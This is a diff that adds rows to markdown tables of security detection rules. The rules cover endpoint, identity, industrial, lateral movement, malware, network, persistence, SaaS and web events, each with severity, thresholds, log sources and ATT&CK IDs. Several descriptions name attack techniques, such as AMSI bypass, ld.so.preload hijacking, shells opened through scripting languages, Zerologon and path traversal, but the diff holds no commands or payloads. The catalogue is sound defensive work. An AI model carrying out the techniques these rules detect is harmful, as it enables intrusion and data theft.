+| ORI-ENDP-023 | Protection of PowerShell passed by | critical | any match | `windows` | T1562.001, T1059.001 | A command that turns off the check of scripts for malware (AMSI). |
+| ORI-ENDP-024 | Old version of PowerShell started | high | any match | `windows` | T1562.010, T1059.001 | PowerShell was started in version 2, which writes no log of its scripts. |
+| ORI-ENDP-025 | Program compiled by a script | medium | any match | `windows` | T1027.004 | A script compiled a program on the computer. |
+| ORI-ENDP-026 | Program started from an unusual folder | high | any match | `windows` | T1036.005, T1564 | A program ran from the recycle bin or a folder of Windows that holds no programs. |
+| ORI-ENDP-027 | Program with two endings | high | any match | `windows` | T1036.007 | A program that pretends to be a document, such as invoice.pdf.exe. |
+| ORI-ENDP-028 | Digital currency miner started | high | any match | `windows`, `linux` | T1496 | A program with the options of a miner. |
+| ORI-ENDP-029 | Program runs from a temporary folder on Linux | medium | any match | `linux` | T1059.004, T1036.005 | A program was started from a folder where everybody can write. |
+| ORI-ENDP-030 | Program may run with the rights of its owner | high | any match | `linux` | T1548.001 | The special right setuid was given to a file. |
+| ORI-ENDP-031 | Kernel module loaded by hand | medium | any match | `linux` | T1547.006 | A module was loaded into the kernel from the command line. |
+| ORI-ENDP-032 | Library that is loaded into every program changed | critical | any match | `linux` | T1574.006 | The file ld.so.preload was changed. Every program then loads the library that it names. |
+| ORI-ENDP-033 | Hidden text decoded and run on Linux | high | any match | `linux` | T1140, T1027 | Encoded text was decoded and given to a shell. |
+| ORI-ENDP-034 | Open port made with a network tool | medium | any match | `linux` | T1095, T1059.004 | A tool waits for connections, or connects a program with the network. |
+| ORI-ENDP-035 | Second account with the rights of root | critical | any match | `linux` | T1136.001 | An account with the number 0 was created. It has all rights, under another name. |
+| ORI-ENDP-036 | Shell opened with a programming language | high | any match | `linux`, `windows` | T1059.006 | A one-line program that opens a full terminal. Attackers do this after they broke in through the web. |
+| ORI-ENDP-037 | Tool that looks for weaknesses started | high | any match | `linux`, `windows` | T1083, T1082 | A known script that searches a Linux server for ways to more rights. |
+| ORI-ENDP-038 | Vulnerable driver loaded | critical | any match | `windows` | T1068, T1562.001 | A driver with a known weakness was loaded. Attackers bring it along to stop security software. |
 
 ### Identity
 
@@ -238,6 +280,34 @@ alert.
 | ORI-IDEN-006 | Account added to the sudo group | high | any match | `linux` | T1098.007, T1548.003 | A user was added to sudo, wheel, admin or docker, which all lead to root. |
 | ORI-IDEN-007 | Password of an administrator reset by another user | medium | any match | `windows` | T1098 | The password of an account with admin in its name was reset. |
 | ORI-IDEN-008 | Repeated failures to gain higher rights | medium | 5 events in 10 min | `linux` | T1548.003 | Five failed uses of sudo or su on one host within ten minutes. |
+| ORI-IDEN-009 | New account that nobody uses | low | something missing after it, 1440 min | `windows`, `linux`, `microsoft_cloud`, `okta` | T1136 | An account was created, and nobody signed in with it for a day. Forgotten accounts are easy to take over. |
+| ORI-IDEN-010 | Rights given for a short time | high | 2 steps in 120 min | `windows`, `linux`, `microsoft_cloud`, `okta` | T1098.007, T1070 | An account was added to a group and removed again within two hours. |
+| ORI-IDEN-011 | Many accounts created at once | medium | 5 different `target_user` in 10 min | `windows`, `linux`, `microsoft_cloud`, `okta` | T1136 | One person created five or more accounts within ten minutes. |
+| ORI-IDEN-012 | Passwords of many users reset by one person | high | 10 different `target_user` in 30 min | `windows`, `linux`, `microsoft_cloud`, `okta` | T1098, T1531 | One person reset the passwords of ten or more users within 30 minutes. |
+| ORI-IDEN-013 | Old security identifier added to an account | critical | any match | `windows` | T1134.005 | The attribute SID history of an account was changed. It gives the rights of another account without a visible group. |
+| ORI-IDEN-014 | Computer account created by a user | medium | any match | `windows` | T1136.002 | A person, not a computer, created a computer account in the domain. Several attacks on Active Directory begin like this. |
+| ORI-IDEN-015 | Account no longer needs Kerberos preauthentication | high | any match | `windows` | T1558.004, T1556 | The setting "do not require Kerberos preauthentication" was turned on. Anybody can then ask for data that reveals the password. |
+| ORI-IDEN-016 | Group policy changed | medium | any match | `windows` | T1484.001 | A group policy object in Active Directory was changed. A policy reaches every computer of the domain. |
+| ORI-IDEN-017 | Protected group template changed | critical | any match | `windows` | T1098, T1484 | The object AdminSDHolder was changed. Its permissions are copied to all privileged accounts every hour. |
+| ORI-IDEN-018 | New trust between domains | critical | any match | `windows` | T1484.002 | A trust to another domain was created. |
+| ORI-IDEN-019 | Administrator role given in Okta | high | any match | `okta` | T1098.003 | A user or a group received an administrator role in Okta. |
+| ORI-IDEN-020 | API token created in Okta | medium | any match | `okta` | T1098.001 | A new token for the API of Okta. It works without a second factor. |
+| ORI-IDEN-021 | Second factors of a user removed in Okta | medium | any match | `okta` | T1556.006 | All second factors of a user were reset, or one was turned off by another person. |
+| ORI-IDEN-022 | New identity provider or federation | critical | any match | `okta`, `microsoft_cloud` | T1484.002 | Somebody added an identity provider, or changed the federation of a domain. Its owner can sign in as any user. |
+| ORI-IDEN-023 | Rules for access changed or deleted | high | any match | `microsoft_cloud`, `okta` | T1556.009 | A conditional access policy or a sign-on policy was changed, turned off or deleted. |
+| ORI-IDEN-024 | Many privileged passwords taken from the vault | high | 10 different `target_user` in 30 min | `cef` | T1555.005 | One person used ten or more different privileged accounts from the password vault within 30 minutes. |
+| ORI-IDEN-025 | Many refused requests to a secrets vault | medium | 20 events in 10 min | `hashicorp_vault` | T1555.005 | Twenty or more refused requests to HashiCorp Vault from one identity within ten minutes. |
+| ORI-IDEN-026 | Audit log of a secrets vault turned off | critical | any match | `hashicorp_vault` | T1562.008 | An audit device of HashiCorp Vault was removed. |
+| ORI-IDEN-027 | New account became administrator and was used | critical | 3 steps in 60 min | `windows`, `linux`, `microsoft_cloud`, `okta` | T1136, T1098.007, T1078 | An account was created, added to a group, and used within one hour. |
+
+### Industrial
+
+| ID | Rule | Severity | Fires on | Logs from | ATT&CK | Description |
+|---|---|---|---|---|---|---|
+| ORI-OTSE-001 | Program of a controller changed | critical | any match | `cef` | T0843, T0857 | A security product for industrial networks saw that a program or firmware was sent to a controller. |
+| ORI-OTSE-002 | New computer talks to a controller | high | new `src_ip` in 30 days | `flow`, `zeek`, `fortigate`, `paloalto`, `cisco` | T0886 | A computer that did not talk to this controller in the last 30 days uses an industrial protocol. |
+| ORI-OTSE-003 | Many controllers contacted by one computer | critical | 20 different `dst_ip` in 10 min | `flow`, `zeek`, `fortigate`, `paloalto`, `cisco` | T0846, T1046 | One computer used industrial protocols with twenty or more devices within ten minutes. |
+| ORI-OTSE-004 | Threat in an industrial network | high | any match | `cef` | T0866 | A security product for industrial networks reported a serious threat. |
 
 ### Lateral movement
 
@@ -249,6 +319,12 @@ alert.
 | ORI-LATM-004 | PowerShell remoting started a process | medium | any match | `windows` | T1021.006 | The host process of Windows Remote Management started a command interpreter. |
 | ORI-LATM-005 | Logon with an account and first use of an admin share | medium | any match | `windows` | T1021.002 | A command line connects to C$ or ADMIN$ of another computer. |
 | ORI-LATM-006 | SSH from one server to many others | medium | 10 different `host` in 10 min | `linux` | T1021.004 | Logons from one internal address on ten or more Linux servers within ten minutes. |
+| ORI-LATM-007 | Password of a domain controller changed without a login | critical | any match | `windows` | T1210 | The account of a computer was changed by "anonymous logon". This is the sign of the attack Zerologon. |
+| ORI-LATM-008 | Program copied to an administrator share | high | any match | `windows` | T1021.002, T1570 | A program was written to a hidden share of another computer. |
+| ORI-LATM-009 | Command started through the management console | high | any match | `windows` | T1021.003 | The management console started a command interpreter. This is remote control over DCOM. |
+| ORI-LATM-010 | Task created on another computer | high | any match | `windows` | T1053.005, T1021 | A scheduled task was created on another computer from the command line. |
+| ORI-LATM-011 | Session of another user taken over | critical | any match | `windows` | T1563.002 | The program tscon switched to the desktop of another user. |
+| ORI-LATM-012 | Remote shell turned on for a virtualization host | medium | any match | `vmware_vsphere` | T1021.004 | SSH was turned on on a VMware ESXi host. Ransomware needs it to reach the disks of virtual machines. |
 
 ### Malware
 
@@ -263,6 +339,10 @@ alert.
 | ORI-RANS-003 | Many files written by one program | high | 500 different `file_path` in 5 min | `windows` | T1486 | One program wrote 500 or more different files within five minutes. |
 | ORI-RANS-004 | File with the ending of known ransomware | critical | any match | `windows` | T1486 | A file was written with an ending or a note that ransomware uses. |
 | ORI-RANS-005 | Services stopped in bulk | high | 10 events in 5 min | `windows` | T1489 | Ten or more commands that stop services or programs within five minutes. |
+| ORI-MALW-005 | Same malicious file on several computers | high | 3 different `host` in 1440 min | `crowdstrike_falcon`, `crowdstrike_alert`, `sentinelone`, `eset_protect`, `trellix_epo`, `carbon_black`, `windows`, `cef` | T1204, T1570 | Security products found the same file on three or more computers within a day. |
+| ORI-MALW-006 | Threat that nothing stopped | critical | something missing after it, 60 min | `windows`, `cef`, `leef`, `fortigate`, `paloalto`, `suricata`, `microsoft_cloud` | T1204 | A serious threat was reported on a computer, and for an hour no product reported that it was blocked or removed. |
+| ORI-MALW-007 | New service or task after a threat | critical | 2 steps in 60 min | `windows`, `cef`, `leef`, `fortigate`, `paloalto`, `suricata`, `microsoft_cloud` | T1543.003, T1053.005 | A threat was found on a computer, and within an hour something was installed there that starts by itself. |
+| ORI-MALW-008 | Log deleted after a threat | critical | 2 steps in 240 min | `windows`, `cef`, `leef`, `fortigate`, `paloalto`, `suricata`, `microsoft_cloud` | T1070.001 | A threat was found on a computer, and within four hours a log was deleted there. |
 
 ### Network
 
@@ -280,6 +360,24 @@ alert.
 | ORI-NETW-010 | ICMP carries data | medium | 20,000,000 `bytes_out` in 60 min | `flow` | T1095 | More than 20 MB of ICMP from one address within an hour. |
 | ORI-NETW-011 | Industrial protocol leaves its zone | critical | any match | `flow`, `fortigate`, `paloalto`, `cisco`, `linux` | T0885, T0886 | Modbus, S7, DNP3, EtherNet/IP or IEC 104 traffic to or from the internet. |
 | ORI-NETW-012 | Flood of denied connections | medium | 5000 events in 5 min | `flow`, `fortigate`, `paloalto`, `cisco`, `linux` | T1498, T1046 | 5,000 or more denied connections from one address within five minutes. |
+| ORI-NETW-013 | Address of a mining pool asked for | high | any match | `zeek`, `bind`, `dnsmasq`, `squid`, `cisco_umbrella` | T1496 | A computer asked for the name of a pool for digital currencies. |
+| ORI-NETW-014 | Directory service on the internet asked | high | any match | `flow`, `fortigate`, `paloalto`, `cisco`, `linux` | T1190 | A connection to a directory service (LDAP) outside the network. Attacks such as Log4Shell use it to load code. |
+| ORI-NETW-015 | Search for remote administration in the network | high | 20 different `dst_ip` in 10 min | `flow`, `fortigate`, `paloalto`, `cisco`, `linux` | T1021.006, T1046 | One computer tried the remote administration port of twenty or more others within ten minutes. |
+| ORI-NETW-016 | File sharing tried on many computers | high | 50 different `dst_ip` in 10 min | `flow`, `fortigate`, `paloalto`, `cisco`, `linux` | T1021.002, T1570 | One computer connected to the file sharing port of fifty or more others within ten minutes. Worms and ransomware do this. |
+| ORI-NETW-017 | Search for databases in the network | medium | 10 different `dst_ip` in 10 min | `flow`, `fortigate`, `paloalto`, `cisco`, `linux` | T1046 | One computer tried database ports of ten or more others within ten minutes. |
+| ORI-NETW-018 | Many kinds of attacks from one address | high | 5 different `rule_name` in 30 min | `suricata`, `snort`, `fortigate`, `paloalto`, `cef` | T1595.002, T1190 | One address set off five or more different signatures within 30 minutes. Somebody tries a set of tools. |
+| ORI-NETW-019 | Attacked server connects to the internet | critical | 2 steps in 10 min | `suricata`, `snort`, `fortigate`, `paloalto`, `flow`, `zeek` | T1190, T1105 | A server was attacked from the internet, and within ten minutes it opened a connection to the internet itself. |
+| ORI-NETW-020 | Many names that do not exist | medium | 100 events in 10 min | `zeek`, `unbound`, `suricata` | T1568.002 | One computer asked for 100 or more names that do not exist within ten minutes. Malware with calculated names does this. |
+| ORI-NETW-021 | Wrong community tried on a device | medium | 5 events in 10 min | `snmp_trap` | T1602.001 | A device reported five or more SNMP requests with a wrong password within ten minutes. |
+| ORI-NETW-022 | Firewall administered from the internet | critical | any match | `fortigate`, `cisco`, `mikrotik`, `huawei` | T1133, T1078 | Somebody signed in to the administration of a firewall or router from an external address. |
+| ORI-NETW-023 | Computer keeps trying forbidden connections | low | 100 events in 10 min | `flow`, `fortigate`, `paloalto`, `cisco`, `linux` | T1071 | A firewall refused 100 or more outgoing connections of one computer within ten minutes. |
+| ORI-NETW-024 | Computer attacks others on the internet | critical | 20 different `dst_ip` in 10 min | `flow`, `fortigate`, `paloalto`, `cisco`, `linux` | T1110, T1046 | One computer connected to the remote logon port of twenty or more external addresses within ten minutes. |
+| ORI-NETW-025 | File sent to a site for anonymous sharing | medium | any match | `squid`, `zeek`, `netskope`, `bluecoat_proxysg`, `cisco_umbrella` | T1567.002, T1567.003 | A request to a site where anybody can leave files or text without an account. |
+| ORI-NETW-026 | Tunnel service used | high | any match | `squid`, `zeek`, `netskope`, `bluecoat_proxysg`, `cisco_umbrella` | T1572, T1102 | A computer talks to a service that opens a way into the network from outside. |
+| ORI-NETW-027 | Name with a changing address asked for | low | any match | `squid`, `zeek`, `bind`, `dnsmasq`, `cisco_umbrella` | T1568 | A computer asked for a name of a service for changing addresses. Malware likes them, and so do home users. |
+| ORI-NETW-028 | Script talks to a chat service | medium | any match | `squid`, `netskope`, `bluecoat_proxysg`, `cef` | T1102 | A request to the programming interface of a chat service. Malware sends stolen data there. |
+| ORI-NETW-029 | Program without a browser loads from the internet | low | any match | `cef`, `bluecoat_proxysg`, `netskope` | T1105, T1071.001 | A request through the proxy by a script or a command line tool. |
+| ORI-NETW-030 | Settings of a network device changed | low | any match | `cisco`, `mikrotik`, `huawei`, `checkpoint`, `fortigate`, `paloalto` | T1562.004 | Somebody changed the configuration of a firewall, router or switch. |
 
 ### Persistence
 
@@ -295,6 +393,30 @@ alert.
 | ORI-PERS-008 | SSH key added from the command line | high | any match | `linux` | T1098.004 | A command wrote to authorized_keys, which gives access without a password. |
 | ORI-PERS-009 | Accessibility program replaced | critical | any match | `windows` | T1546.008 | Sticky keys or a similar program was changed so that it opens a shell at the logon screen. |
 | ORI-PERS-010 | File written to the startup folder | medium | any match | `windows` | T1547.001 | A script or program was placed in a folder whose content starts at logon. |
+| ORI-PERS-011 | Hidden task in the management of Windows | high | any match | `windows` | T1546.003 | A permanent event subscription was created. It starts a program without a service or a task. |
+| ORI-PERS-012 | Program bound to the start of another one | high | any match | `windows` | T1546.012 | A debugger was set for a program, so that something else starts in its place. |
+| ORI-PERS-013 | Program added to the logon of Windows | high | any match | `windows` | T1547.004 | The programs that Windows starts at every logon were changed. |
+| ORI-PERS-014 | Library for every program registered | high | any match | `windows` | T1546.010 | A library was registered that most programs load. |
+| ORI-PERS-015 | Remote desktop turned on | medium | any match | `windows` | T1021.001, T1112 | The setting that forbids remote desktop was changed. |
+| ORI-PERS-016 | Component of a user replaced | medium | any match | `windows` | T1546.015 | A component was registered for one user only. It is then used in place of the one of the system. |
+| ORI-PERS-017 | Printer driver with a new library | medium | any match | `windows` | T1547.012, T1068 | The printer service wrote a library into the folder for drivers. |
+| ORI-PERS-018 | Start scripts of the shell changed | medium | any match | `linux` | T1546.004 | A file that runs at every logon on Linux was changed from the command line. |
+
+### Saas
+
+| ID | Rule | Severity | Fires on | Logs from | ATT&CK | Description |
+|---|---|---|---|---|---|---|
+| ORI-SAAS-001 | Protection of a code branch removed | medium | any match | `github_audit` | T1562.001 | The protection of a branch in GitHub was deleted or passed by. |
+| ORI-SAAS-002 | Private code made public | critical | any match | `github_audit` | T1213.003, T1567.001 | The visibility of a repository in GitHub was changed to public. |
+| ORI-SAAS-003 | Many repositories copied | high | 20 different `host` in 10 min | `github_audit` | T1213.003 | One user copied twenty or more different repositories within ten minutes. |
+| ORI-SAAS-004 | Second factor no longer required for the organization | critical | any match | `github_audit` | T1556.006 | GitHub does not require a second factor from the members any more. |
+| ORI-SAAS-005 | New key for code repositories | low | any match | `github_audit` | T1098.001 | A key or token with access to repositories was added in GitHub. |
+| ORI-SAAS-006 | Code repository sends events to a new address | medium | any match | `github_audit` | T1020 | A webhook was added in GitHub. |
+| ORI-SAAS-007 | Export of chat messages started | high | any match | `slack_audit` | T1213.005 | Somebody started an export of Slack. |
+| ORI-SAAS-008 | Slack reports unusual behaviour | medium | any match | `slack_audit` | T1078.004 | Slack found a session that does not fit the user. |
+| ORI-SAAS-009 | Many files downloaded from Box | high | 200 events in 10 min | `json` | T1530 | One user downloaded 200 or more files from Box within ten minutes. |
+| ORI-SAAS-010 | Member added to an administrator group in Jira | medium | any match | `atlassian_audit` | T1098.007 | A user was added to a group with administrator rights. |
+| ORI-SAAS-011 | Protection of a website removed at Cloudflare | medium | any match | `json` | T1562.007 | A firewall rule, a zone setting or an access policy was deleted. |
 
 ### Web
 
@@ -308,3 +430,10 @@ alert.
 | ORI-WEBA-006 | Possible web shell | critical | any match | `web`, `fortigate`, `paloalto` | T1505.003 | Requests to a script in an upload folder, or with a parameter that names a command. |
 | ORI-WEBA-007 | Many server errors | low | 200 events in 5 min | `web`, `fortigate`, `paloalto` | T1499 | 200 or more answers with an error of the server within five minutes. |
 | ORI-WEBA-008 | Password guessing against a database | high | 10 events in 5 min | `postgresql`, `mysql` | T1110 | Ten failed logons to a database server within five minutes. |
+| ORI-WEBA-009 | Web server gave away a file outside its folder | critical | any match | `web`, `iis`, `haproxy`, `traefik`, `caddy`, `cloudflare_http` | T1190, T1083 | A request with "../" or its encoded form was answered with success. |
+| ORI-WEBA-010 | Secret file of a website opened | critical | any match | `web`, `iis`, `haproxy`, `traefik`, `caddy`, `cloudflare_http` | T1552.001, T1190 | Somebody loaded a file with passwords or the source code from a website. |
+| ORI-WEBA-011 | Attack on the web interface of Exchange | critical | any match | `iis`, `web` | T1190 | A request that is only used to attack Microsoft Exchange. |
+| ORI-WEBA-012 | File uploaded with a request that should not exist | high | any match | `web`, `iis`, `haproxy`, `traefik`, `caddy`, `cloudflare_http` | T1505.003 | A server accepted a file with the method PUT. |
+| ORI-WEBA-013 | Administration page open to the internet | medium | any match | `web`, `iis`, `haproxy`, `traefik`, `caddy`, `cloudflare_http` | T1190, T1133 | An administration page was opened from an external address. |
+| ORI-WEBA-014 | Password guessing against WordPress | medium | 20 events in 5 min | `web`, `iis`, `haproxy`, `traefik`, `caddy`, `cloudflare_http` | T1110.004 | Twenty or more requests to an interface of WordPress that accepts many passwords at once. |
+| ORI-WEBA-015 | Web firewall passed after many blocked attacks | high | 2 steps in 30 min | `f5_asm`, `aws_waf`, `modsecurity`, `cloudflare_http`, `web` | T1190 | A web application firewall blocked ten requests of an address, and then one was answered with success. The attacker may have found a way. |
